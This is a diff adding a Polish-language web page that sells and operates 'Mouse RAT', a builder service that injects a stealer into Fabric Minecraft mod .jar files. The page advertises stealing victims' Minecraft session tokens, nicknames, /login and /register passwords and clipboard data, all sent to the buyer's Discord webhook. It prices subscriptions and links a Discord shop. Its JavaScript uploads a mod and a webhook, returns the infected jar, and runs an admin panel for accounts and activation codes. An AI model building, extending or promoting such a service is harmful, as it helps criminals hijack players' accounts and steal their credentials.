@@ -1,0 +1,327 @@
+<!doctype html>
+<html lang="pl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Mouse — RAT</title>
+<link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600;700;800&family=Geist+Mono:wght@400;500&display=swap" rel="stylesheet">
+<script src="https://cdn.tailwindcss.com/3.4.17"></script>
+<style>
+:root{color-scheme:dark;--s:#09090b;--ln:rgba(255,255,255,.08);--tx:#f4f4f5;--mu:#8b8b94;--ac:#4f7cff;--ok:#34d399}
+html,body{height:100%;margin:0;background:#000;color:var(--tx);font-family:Geist,system-ui,sans-serif;overflow-x:hidden}
+.mono{font-family:"Geist Mono",monospace}.mu{color:var(--mu)}.ac{color:var(--ac)}
+#amb{position:fixed;inset:0;pointer-events:none;z-index:0;overflow:hidden}
+#fx{position:absolute;inset:0;width:100%;height:100%}
+#amb pre{position:absolute;left:2vw;top:0;margin:0;font:11px/1.7 "Geist Mono",monospace;color:rgba(79,124,255,.09);animation:drift 60s linear infinite;white-space:pre}
+#amb i{position:absolute;width:640px;height:640px;left:var(--gx,60%);top:var(--gy,20%);translate:-50% -50%;background:radial-gradient(circle,rgba(79,124,255,.10),transparent 65%);transition:left 1.2s,top 1.2s}
+@keyframes drift{to{transform:translateY(-50%)}}
+header{position:fixed;left:0;right:0;top:0;z-index:30;background:linear-gradient(rgba(0,0,0,.85) 40%,transparent)}
+.bar{max-width:1180px;margin:0 auto;padding:14px 20px;display:flex;align-items:center;gap:14px}
+.logo{display:flex;align-items:center;gap:9px;font-weight:700}
+.logo b{width:22px;height:22px;border-radius:7px;background:conic-gradient(from 200deg,#e11d48,#fb7185,#e11d48);display:grid;place-items:center}
+.logo b::after{content:"";width:8px;height:8px;border-radius:3px;background:#000}
+.pill{position:relative;display:flex;padding:4px;border:1px solid var(--ln);border-radius:999px;background:rgba(255,255,255,.03);backdrop-filter:blur(14px);margin:0 auto}
+.pill button{position:relative;z-index:1;padding:7px 18px;border-radius:999px;font-size:13px;font-weight:500;color:var(--mu);background:none;border:0;cursor:pointer}
+.pill button.on,.pill button:hover{color:#fff}
+#ind{position:absolute;top:4px;bottom:4px;left:0;border-radius:999px;background:rgba(255,255,255,.1);transition:.55s}
+.btn{display:inline-flex;align-items:center;gap:8px;padding:9px 16px;border-radius:10px;font-size:13px;font-weight:600;border:1px solid var(--ln);background:rgba(255,255,255,.04);color:#fff;cursor:pointer;transition:.25s}
+.btn:hover{background:rgba(255,255,255,.09);transform:translateY(-1px)}
+.btn.w{background:#fff;color:#000;border-color:#fff}
+main{position:relative;z-index:1;max-width:1180px;margin:0 auto;padding:110px 20px 60px}
+section[data-v]{display:none}section[data-v].on{display:block}
+.on [data-r]{animation:up .8s both;animation-delay:calc(var(--i,0)*80ms)}
+@keyframes up{from{opacity:0;transform:translateY(22px);filter:blur(8px)}}
+h1{font-size:clamp(40px,6.2vw,68px);line-height:1;letter-spacing:-.045em;font-weight:700;margin:0}
+.caret::after{content:"";display:inline-block;width:3px;height:.85em;margin-left:4px;background:var(--ac);animation:blink 1s steps(1) infinite}
+@keyframes blink{50%{opacity:0}}
+.tag{display:inline-flex;align-items:center;gap:6px;padding:4px 10px;border-radius:999px;font-size:11px;border:1px solid var(--ln);background:rgba(255,255,255,.03);color:var(--mu)}
+.dot{width:6px;height:6px;border-radius:50%;background:var(--ok);animation:ping 2s infinite}
+@keyframes ping{70%{box-shadow:0 0 0 7px transparent}}
+.panel{border:1px solid var(--ln);border-radius:18px;background:linear-gradient(180deg,#0d0d10,#060607);padding:18px}
+.grid3{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}
+.card{position:relative;overflow:hidden;border:1px solid var(--ln);background:var(--s);border-radius:15px;padding:14px}
+.big{font-size:clamp(40px,8vw,92px);line-height:.92;letter-spacing:-.05em;font-weight:800;text-transform:uppercase;margin:0}
+.sect{margin-top:110px;padding-top:50px;border-top:1px solid;border-image:linear-gradient(90deg,transparent,rgba(79,124,255,.6),transparent) 1}
+.in{width:100%;padding:11px 14px;border-radius:12px;border:1px solid var(--ln);background:var(--s);color:#fff;font:inherit;font-size:14px}
+.drop{display:grid;place-items:center;text-align:center;gap:6px;padding:30px 16px;border:1px dashed rgba(255,255,255,.18);border-radius:14px;background:var(--s);cursor:pointer}
+.drop.over{border-color:var(--ac);background:#0c0c11}
+.bar{height:6px;border-radius:9px;background:rgba(255,255,255,.08);overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--ac),#9db4ff);transition:width .2s}
+dialog{background:#0d0d10;color:var(--tx);border:1px solid var(--ln);border-radius:18px;padding:26px;width:min(380px,92vw)}
+dialog::backdrop{background:rgba(0,0,0,.72);backdrop-filter:blur(6px)}
+.err{color:#f87171;font-size:12px;min-height:16px}
+table{width:100%;border-collapse:collapse;font-size:14px}
+th,td{padding:12px 14px;text-align:left;border-bottom:1px solid var(--ln)}
+@media(max-width:860px){.two{grid-template-columns:1fr!important}.hide-s{display:none}}
+</style>
+</head>
+<body>
+<div id="amb"><canvas id="fx" aria-hidden="true"></canvas><i></i><pre id="code"></pre></div>
+<header><div class="bar">
+  <div class="logo"><b></b>Mouse<span class="tag hide-s"><span class="dot"></span>RAT</span></div>
+  <nav class="pill" id="nav"><span id="ind"></span>
+    <button data-go="start">Start</button>
+    <button data-go="konto" id="navKonto" style="display:none">Builder</button>
+    <button data-go="admin" id="navAdmin" style="display:none">Admin</button>
+  </nav>
+  <button class="btn w" id="auth">Zaloguj się</button>
+</div></header>
+<main>
+<section data-v="start">
+  <div class="grid two gap-10 items-start" style="grid-template-columns:1fr 1fr">
+    <div>
+      <span class="tag" data-r style="--i:0"><span class="dot"></span>Tylko jedna rzecz</span>
+      <h1 class="mt-5" data-r style="--i:1">Mouse<br><span class="ac caret" id="hw">RAT</span></h1>
+      <p class="mu mt-5 max-w-md" data-r style="--i:2;line-height:1.6">Wstrzykuje się do moda Fabric. Bierze nick, token sesji Minecraft, łapie /login i /register z czatu oraz dane z clipboarda. Wszystko leci na Twój webhook Discord.</p>
+      <div class="panel mt-7" data-r style="--i:3">
+        <div class="font-semibold">RAT</div>
+        <p class="mu text-sm mt-2" style="line-height:1.6">Dostajesz login i hasło. Sesja premium + komendy logowania + to, co ofiara skopiuje. Na razie jest tylko to.</p>
+        <div class="flex gap-2 mt-4"><a class="btn w" href="https://discord.gg/cheapshop" target="_blank">Kup na Cheap Shop</a></div>
+      </div>
+    </div>
+    <div>
+      <div class="card">
+        <div class="font-semibold text-sm">RAT</div>
+        <div class="mu text-xs mt-1">Mouse · Minecraft</div>
+        <span class="tag mt-3">Login + hasło + token</span>
+      </div>
+    </div>
+  </div>
+  <div class="sect">
+    <p class="mono text-xs ac mb-4">Tylko na Discordzie</p>
+    <h2 class="big">RAT kupujesz<br><span class="ac">tylko</span> na Cheap Shop.</h2>
+    <p class="mu mt-6 max-w-lg">Lifetime 50 zł · Miesiąc 30 zł. Wejdź na Discord i weź dostęp.</p>
+    <a class="btn w mt-7" href="https://discord.gg/cheapshop" target="_blank">Cheap Shop Discord</a>
+  </div>
+</section>
+
+<section data-v="konto">
+  <div class="flex justify-between items-end">
+    <div><h1 style="font-size:clamp(30px,4.5vw,46px)">Builder</h1><p class="mu mt-2" id="uInfo"></p></div>
+    <button class="btn" id="out">Wyloguj</button>
+  </div>
+  <div id="actBox" class="panel mt-6" style="display:none">
+    <p class="font-semibold">Aktywuj konto</p>
+    <input class="in mt-3" id="actCode" placeholder="MOUSE-XXXXXXXX">
+    <button class="btn w mt-3" id="actBtn">Aktywuj</button>
+    <div class="err" id="actErr"></div>
+  </div>
+  <div id="builder" class="panel mt-6" style="display:none">
+    <label class="mu text-xs">Webhook Discord</label>
+    <input class="in mt-1" id="hook" placeholder="https://discord.com/api/webhooks/...">
+    <label class="drop mt-4" id="drop"><input type="file" id="file" accept=".jar" hidden><span>Przeciągnij plik .jar</span><span class="mu text-xs" id="fName">lub kliknij</span></label>
+    <button class="btn w mt-3" id="go" disabled>Przetwórz</button>
+    <div id="prog" class="mt-4" style="display:none"><div class="bar"><i id="fill"></i></div><p class="mu text-xs mt-1" id="pct">0%</p></div>
+    <div id="done" class="mt-4" style="display:none"><p class="ac">Gotowe</p><button class="btn w mt-2" id="dl">Pobierz</button></div>
+    <div class="err" id="err"></div>
+  </div>
+</section>
+
+<section data-v="admin">
+  <h1 style="font-size:clamp(30px,4.5vw,46px)">Admin</h1>
+  <div class="grid two gap-6 mt-8" style="grid-template-columns:1fr 1fr">
+    <div class="panel">
+      <p class="font-semibold">Nowe konto</p>
+      <input class="in mt-3" id="nEmail" placeholder="login">
+      <input class="in mt-2" id="nPass" placeholder="hasło">
+      <input class="in mt-2" id="nDays" type="number" value="30" placeholder="dni">
+      <button class="btn w mt-3" id="nCreate">Utwórz</button>
+    </div>
+    <div class="panel">
+      <p class="font-semibold">Kod aktywacyjny</p>
+      <input class="in mt-3" id="cUses" type="number" value="1">
+      <input class="in mt-2" id="cNote" placeholder="notatka">
+      <button class="btn w mt-3" id="cGen">Generuj</button>
+      <p class="mono mt-3 ac" id="cOut"></p>
+    </div>
+  </div>
+  <div class="panel mt-6"><table><thead><tr><th>Login</th><th>Status</th><th>Rola</th></tr></thead><tbody id="uTable"></tbody></table></div>
+</section>
+</main>
+
+<dialog id="dlg">
+  <form id="af">
+    <h2 class="text-xl font-bold">Zaloguj się</h2>
+    <input class="in mt-4" id="un" placeholder="login" required>
+    <input class="in mt-2" id="pw" type="password" placeholder="hasło" required>
+    <div class="err" id="er"></div>
+    <div class="flex gap-2 mt-3"><button class="btn w flex-1">Wejdź</button><button class="btn" type="button" id="cx">Anuluj</button></div>
+  </form>
+</dialog>
+
+<script>
+const API = '';
+const $ = s => document.querySelector(s), $$ = s => [...document.querySelectorAll(s)];
+let token = sessionStorage.getItem('mouse_token') || null;
+let user = null;
+let result = null;
+
+async function api(path, opt = {}) {
+  const h = opt.headers || {};
+  if (token) h.Authorization = 'Bearer ' + token;
+  if (!(opt.body instanceof FormData) && !(opt.body instanceof URLSearchParams)) h['Content-Type'] = 'application/json';
+  const r = await fetch(API + path, { ...opt, headers: h });
+  if (r.status === 401) { logout(); throw new Error('Sesja wygasła'); }
+  const d = await r.json().catch(() => ({}));
+  if (!r.ok) throw new Error(d.detail || 'Błąd');
+  return d;
+}
+
+async function loadMe() {
+  if (!token) return;
+  try { user = await api('/api/me'); } catch { user = null; token = null; }
+  updNav();
+}
+
+function updNav() {
+  $('#auth').textContent = user ? user.email : 'Zaloguj się';
+  $('#navKonto').style.display = user ? '' : 'none';
+  $('#navAdmin').style.display = user?.role === 'admin' ? '' : 'none';
+}
+
+function logout() {
+  token = null; user = null;
+  sessionStorage.removeItem('mouse_token');
+  updNav(); go('start');
+}
+
+$('#auth').onclick = () => { if (!user) $('#dlg').showModal(); else go('konto'); };
+$('#cx').onclick = () => $('#dlg').close();
+$('#out').onclick = logout;
+
+$('#af').onsubmit = async e => {
+  e.preventDefault();
+  $('#er').textContent = '';
+  try {
+    const form = new URLSearchParams();
+    form.append('username', $('#un').value.trim());
+    form.append('password', $('#pw').value);
+    const d = await api('/api/login', { method: 'POST', body: form });
+    token = d.access_token;
+    sessionStorage.setItem('mouse_token', token);
+    user = d.user;
+    $('#dlg').close();
+    updNav();
+    go(user.role === 'admin' ? 'admin' : 'konto');
+  } catch (err) { $('#er').textContent = err.message; }
+};
+
+function renderKonto() {
+  $('#uInfo').textContent = user.email + ' · ' + user.status;
+  $('#actBox').style.display = user.status === 'active' ? 'none' : 'block';
+  $('#builder').style.display = user.status === 'active' ? 'block' : 'none';
+}
+
+$('#actBtn').onclick = async () => {
+  try {
+    const form = new FormData();
+    form.append('code', $('#actCode').value.trim());
+    await api('/api/activate', { method: 'POST', body: form });
+    user.status = 'active';
+    renderKonto();
+  } catch (e) { $('#actErr').textContent = e.message; }
+};
+
+const drop = $('#drop'), fi = $('#file');
+drop.onclick = () => fi.click();
+fi.onchange = () => { if (fi.files[0]) { $('#fName').textContent = fi.files[0].name; $('#go').disabled = false; } };
+['dragover','dragenter'].forEach(ev => drop.addEventListener(ev, e => { e.preventDefault(); drop.classList.add('over'); }));
+['dragleave','drop'].forEach(ev => drop.addEventListener(ev, e => { e.preventDefault(); drop.classList.remove('over'); }));
+drop.ondrop = e => { fi.files = e.dataTransfer.files; fi.onchange(); };
+
+$('#go').onclick = async () => {
+  const webhook = $('#hook').value.trim();
+  if (!webhook.includes('discord.com/api/webhooks/')) { $('#err').textContent = 'Zły webhook'; return; }
+  $('#err').textContent = '';
+  $('#prog').style.display = 'block';
+  $('#done').style.display = 'none';
+  let p = 0;
+  const iv = setInterval(() => { p = Math.min(p + 5, 90); $('#fill').style.width = p + '%'; $('#pct').textContent = p + '%'; }, 100);
+  try {
+    const form = new FormData();
+    form.append('file', fi.files[0]);
+    form.append('webhook', webhook);
+    result = await api('/api/upload', { method: 'POST', body: form });
+    clearInterval(iv);
+    $('#fill').style.width = '100%';
+    $('#pct').textContent = '100%';
+    $('#done').style.display = 'block';
+  } catch (e) { clearInterval(iv); $('#err').textContent = e.message; }
+};
+
+$('#dl').onclick = () => {
+  fetch(result.download, { headers: { Authorization: 'Bearer ' + token } })
+    .then(r => r.blob()).then(b => {
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(b);
+      a.download = result.name;
+      a.click();
+    });
+};
+
+async function loadAdmin() {
+  try {
+    const users = await api('/api/admin/users');
+    $('#uTable').innerHTML = users.map(u => `<tr><td>${u.email}</td><td>${u.status}</td><td>${u.role}</td></tr>`).join('');
+  } catch {}
+}
+
+$('#nCreate').onclick = async () => {
+  const form = new FormData();
+  form.append('email', $('#nEmail').value);
+  form.append('password', $('#nPass').value);
+  form.append('days', $('#nDays').value || 30);
+  try { await api('/api/admin/create_user', { method: 'POST', body: form }); loadAdmin(); } catch (e) { alert(e.message); }
+};
+
+$('#cGen').onclick = async () => {
+  const form = new FormData();
+  form.append('uses', $('#cUses').value || 1);
+  form.append('note', $('#cNote').value || '');
+  try { const d = await api('/api/admin/codes', { method: 'POST', body: form }); $('#cOut').textContent = d.code; } catch (e) { alert(e.message); }
+};
+
+const names = ['start','konto','admin'];
+function go(v) {
+  if (!names.includes(v)) v = 'start';
+  if ((v === 'konto' || v === 'admin') && !user) { v = 'start'; $('#dlg').showModal(); }
+  if (v === 'admin' && user?.role !== 'admin') v = 'konto';
+  $$('section').forEach(s => s.classList.toggle('on', s.dataset.v === v));
+  $$('#nav button').forEach(b => b.classList.toggle('on', b.dataset.go === v));
+  if (v === 'konto') renderKonto();
+  if (v === 'admin') loadAdmin();
+  if (v === 'start') cycle($('#hw'), ['RAT','login','hasło']);
+  history.replaceState(null, '', '#' + v);
+}
+document.addEventListener('click', e => { const b = e.target.closest('[data-go]'); if (b) go(b.dataset.go); });
+function cycle(el, words) { el.textContent = words[0]; }
+$('#code').textContent = 'const session = getMinecraftSession();\nsend(webhook, nick + token);\n// /login /register\nclipboard...';
+
+/* tło z cząsteczkami */
+(function(){
+  const c=$("#fx"),x=c.getContext("2d"),col=["79,124,255","157,180,255","124,92,255"],K=[];
+  let W=0,H=0,P=[],t=0,mx=-999,my=-999,raf=0;
+  function size(){const d=Math.min(devicePixelRatio||1,2);W=innerWidth;H=innerHeight;c.width=W*d;c.height=H*d;x.setTransform(d,0,0,d,0,0);
+    P=Array.from({length:Math.min(110,Math.round(W*H/13000))},()=>({x:Math.random()*W,y:Math.random()*H,vx:(Math.random()-.5)*.35,vy:(Math.random()-.5)*.35,r:Math.random()*1.4+.6,c:col[Math.random()*3|0]}))}
+  function frame(){t+=.004;x.globalCompositeOperation="source-over";x.clearRect(0,0,W,H);x.globalCompositeOperation="lighter";
+    [[0,"79,124,255",.2],[2.1,"124,92,255",.15],[4.2,"45,182,124",.07]].forEach(([p,k,a],i)=>{const cx=W*(.5+.38*Math.sin(t*(.7+i*.2)+p)),cy=H*(.45+.3*Math.cos(t*(.5+i*.15)+p*1.3)),r=Math.max(W,H)*.42,g=x.createRadialGradient(cx,cy,0,cx,cy,r);g.addColorStop(0,`rgba(${k},${a})`);g.addColorStop(1,`rgba(${k},0)`);x.fillStyle=g;x.fillRect(0,0,W,H)});
+    for(const p of P){p.x+=p.vx;p.y+=p.vy;if(p.x<0||p.x>W)p.vx*=-1;if(p.y<0||p.y>H)p.vy*=-1;const dx=mx-p.x,dy=my-p.y,d=Math.hypot(dx,dy);if(d<160&&d>1){p.x+=dx/d*.35;p.y+=dy/d*.35}}
+    x.lineWidth=1;
+    for(let i=0;i<P.length;i++){const a=P[i];
+      for(let j=i+1;j<P.length;j++){const b=P[j],dx=a.x-b.x,dy=a.y-b.y,q=dx*dx+dy*dy;if(q<16900){x.strokeStyle=`rgba(${a.c},${(1-Math.sqrt(q)/130)*.35})`;x.beginPath();x.moveTo(a.x,a.y);x.lineTo(b.x,b.y);x.stroke()}}
+      const dx=a.x-mx,dy=a.y-my,q=dx*dx+dy*dy;if(q<28900){x.strokeStyle=`rgba(157,180,255,${(1-Math.sqrt(q)/170)*.6})`;x.beginPath();x.moveTo(a.x,a.y);x.lineTo(mx,my);x.stroke()}
+      x.fillStyle=`rgba(${a.c},.9)`;x.beginPath();x.arc(a.x,a.y,a.r,0,6.283);x.fill()}
+    if(mx>0){const g=x.createRadialGradient(mx,my,0,mx,my,180);g.addColorStop(0,"rgba(79,124,255,.18)");g.addColorStop(1,"rgba(79,124,255,0)");x.fillStyle=g;x.fillRect(mx-180,my-180,360,360)}
+    if(Math.random()<.006)K.push({x:Math.random()*W*.8,y:-10,vx:5+Math.random()*3,vy:3+Math.random()*2});
+    for(let i=K.length-1;i>=0;i--){const k=K[i];k.x+=k.vx;k.y+=k.vy;const tx=k.x-k.vx*14,ty=k.y-k.vy*14,g=x.createLinearGradient(tx,ty,k.x,k.y);g.addColorStop(0,"rgba(157,180,255,0)");g.addColorStop(1,"rgba(220,230,255,.9)");x.strokeStyle=g;x.lineWidth=1.6;x.beginPath();x.moveTo(tx,ty);x.lineTo(k.x,k.y);x.stroke();if(k.x>W+50||k.y>H+50)K.splice(i,1)}
+    raf=requestAnimationFrame(frame)}
+  size();frame();
+  addEventListener("resize",()=>{if(innerWidth!==W||Math.abs(innerHeight-H)>150){size()}});
+  addEventListener("pointermove",e=>{mx=e.clientX;my=e.clientY},{passive:true});
+  addEventListener("pointerout",e=>{if(!e.relatedTarget){mx=my=-999}});
+})();
+
+loadMe().then(() => go(location.hash.slice(1) || 'start'));
+</script>
+</body>
+</html>
